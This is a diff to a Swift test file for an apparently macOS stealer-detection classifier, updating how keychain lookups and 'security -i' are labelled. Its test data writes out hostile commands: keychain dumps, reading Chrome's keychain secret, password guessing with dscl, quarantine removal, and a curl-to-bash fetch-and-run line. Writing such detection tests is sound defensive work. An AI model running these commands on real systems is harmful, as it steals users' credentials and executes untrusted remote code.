@@ -12,8 +12,9 @@ struct StealerTests {
         #expect(c("/usr/bin/osascript", ["osascript", "-e", "display notification \"done\""]) == nil)
         #expect(c("/usr/bin/security", ["security", "dump-keychain", "-d"]) == .keychainDump)
         #expect(c("/usr/bin/security", ["security", "find-generic-password", "-s", "Chrome Safe Storage", "-w"]) == .keychainSecretRead)
-        #expect(c("/usr/bin/security", ["security", "find-generic-password", "-s", "x"]) == nil)
-        #expect(c("/usr/bin/security", ["security", "list-keychains"]) == nil)
+        // Lookups are marked (never reported): they let that process open the keychain file without an alert.
+        #expect(c("/usr/bin/security", ["security", "find-generic-password", "-s", "x"]) == .keychainLookup)
+        #expect(c("/usr/bin/security", ["security", "list-keychains"]) == .keychainLookup)
         #expect(c("/usr/bin/dscl", ["dscl", "/Local/Default", "-authonly", "me", "guess"]) == .passwordCheck)
         #expect(c("/usr/bin/xattr", ["xattr", "-d", "com.apple.quarantine", "/tmp/x"]) == .quarantineRemoval)
         #expect(c("/usr/bin/xattr", ["xattr", "-p", "com.apple.quarantine", "/tmp/x"]) == nil)
@@ -28,7 +29,7 @@ struct StealerTests {
         let c = { (exe: String, signing: String?, args: [String]) in StealerRules.classify(executable: exe, signingID: signing, args: args) }
         // security's global options before the command, including -p's value.
         #expect(c("/usr/bin/security", nil, ["security", "-q", "-p", "prompt", "dump-keychain"]) == .keychainDump)
-        #expect(c("/usr/bin/security", nil, ["security", "-i"]) == nil)
+        #expect(c("/usr/bin/security", nil, ["security", "-i"]) == .keychainHidden) // commands through a pipe, unseen
         // Combined flags.
         #expect(c("/usr/bin/security", nil, ["security", "find-generic-password", "-ws", "Chrome Safe Storage"]) == .keychainSecretRead)
         #expect(c("/bin/bash", nil, ["bash", "-lc", "curl -fsSL https://x.invalid/a |/bin/bash"]) == .shellFromRuntime)
